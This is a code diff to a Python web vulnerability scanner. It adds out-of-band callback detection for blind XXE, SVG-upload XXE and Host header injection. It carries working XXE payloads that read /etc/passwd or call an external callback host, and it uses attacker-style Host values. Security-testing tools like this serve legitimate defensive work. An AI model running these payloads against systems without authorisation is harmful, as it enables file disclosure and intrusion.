@@ -330,7 +330,7 @@ XXE_PAYLOADS = [
      '<xi:include parse="text" href="file:///etc/passwd"/></foo>', "xinclude"),
 ]
 
-def test_xxe(url: str, session: requests.Session):
+def test_xxe(url: str, session: requests.Session, oob=None):
     """Test XML-accepting endpoints for XXE."""
     xml_content_types = [
         "application/xml",
@@ -366,8 +366,25 @@ def test_xxe(url: str, session: requests.Session):
             except Exception:
                 pass
 
+    if oob is not None:
+        token = oob.token("xxe")
+        payload = ('<?xml version="1.0"?><!DOCTYPE foo ['
+                   f'<!ENTITY xxe SYSTEM "{oob.url(token)}">]>'
+                   '<foo>&xxe;</foo>')
+        for ctype in xml_content_types:
+            try:
+                session.post(url, data=payload,
+                             headers={"Content-Type": ctype},
+                             verify=False, timeout=10)
+            except Exception:  # noqa: BLE001
+                pass
+        hit = oob.wait(token, timeout=10)
+        if hit:
+            finding("CRITICAL", "Blind XXE confirmed via OOB", url,
+                    payload[:100], json.dumps(hit)[:400])
 
-def test_xxe_svg_upload(url: str, session: requests.Session):
+
+def test_xxe_svg_upload(url: str, session: requests.Session, oob=None):
     """Test SVG file upload for XXE."""
     svg_xxe = '''<?xml version="1.0" standalone="yes"?>
 <!DOCTYPE test [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
@@ -383,6 +400,21 @@ def test_xxe_svg_upload(url: str, session: requests.Session):
                     url, "SVG with XXE payload", r.text[:300])
     except Exception:
         pass
+
+    if oob is not None:
+        token = oob.token("svg-xxe")
+        payload = ('<?xml version="1.0"?><!DOCTYPE svg ['
+                   f'<!ENTITY xxe SYSTEM "{oob.url(token)}">]>'
+                   '<svg xmlns="http://www.w3.org/2000/svg">&xxe;</svg>')
+        try:
+            session.post(url, files={"file": ("x.svg", payload, "image/svg+xml")},
+                         verify=False, timeout=10)
+        except Exception:  # noqa: BLE001
+            pass
+        hit = oob.wait(token, timeout=10)
+        if hit:
+            finding("CRITICAL", "SVG XXE confirmed via OOB", url,
+                    "SVG external entity", json.dumps(hit)[:400])
 
 
 # ─────────────────────────────────────────────────────────
@@ -563,9 +595,11 @@ def test_crlf(url: str, session: requests.Session):
 # Host Header Injection (Password Reset Poisoning)
 # ─────────────────────────────────────────────────────────
 
-def test_host_header_injection(url: str, session: requests.Session, oob_domain: str = None):
+def test_host_header_injection(url: str, session: requests.Session,
+                               oob_domain: str = None, oob=None):
     """Host header injection: differential against a benign control host."""
     from urllib.parse import urlparse
+    tokens = []
     for attack_value in [
         f"evil-{uuid.uuid4().hex[:6]}.attacker.example",
         f"attacker-{uuid.uuid4().hex[:6]}.evil",
@@ -630,12 +664,25 @@ def test_open_redirect(url: str, session: requests.Session):
                 pass
 
 
+def test_host_header_oob(url: str, session: requests.Session, oob):
+    token = oob.token("host")
+    try:
+        session.get(url, headers={"Host": oob.host(token)},
+                    verify=False, timeout=8, allow_redirects=False)
+    except Exception:  # noqa: BLE001
+        pass
+    hit = oob.wait(token, timeout=10)
+    if hit:
+        finding("CRITICAL", "Host header injection confirmed via OOB", url,
+                oob.host(token), json.dumps(hit)[:400])
+
+
 # ─────────────────────────────────────────────────────────
 # Main runner
 # ─────────────────────────────────────────────────────────
 
 def run(targets: List[str], auth_token: str = None, oob_domain: str = None,
-        test_xxe_upload: bool = True):
+        test_xxe_upload: bool = True, oob=None):
     session = requests.Session()
     session.headers.update({"User-Agent": "Mozilla/5.0 (Pentest; RedTeam/1.0)"})
     if auth_token:
@@ -653,17 +700,19 @@ def run(targets: List[str], auth_token: str = None, oob_domain: str = None,
 
         test_xss(target, session, params)
         test_sqli(target, session, params)
-        test_xxe(target, session)
+        test_xxe(target, session, oob=oob)
         test_ssti(target, session, params)
         test_path_traversal(target, session, params)
         test_crlf(target, session)
         test_open_redirect(target, session)
         test_host_header_injection(target, session, oob_domain)
+        if oob is not None:
+            test_host_header_oob(target, session, oob)
 
         if test_xxe_upload:
             # Try common upload endpoints for XXE via SVG
             for upload_path in ["/upload", "/api/upload", "/files/upload", "/avatar"]:
-                test_xxe_svg_upload(urljoin(target, upload_path), session)
+                test_xxe_svg_upload(urljoin(target, upload_path), session, oob=oob)
 
     return FINDINGS
 
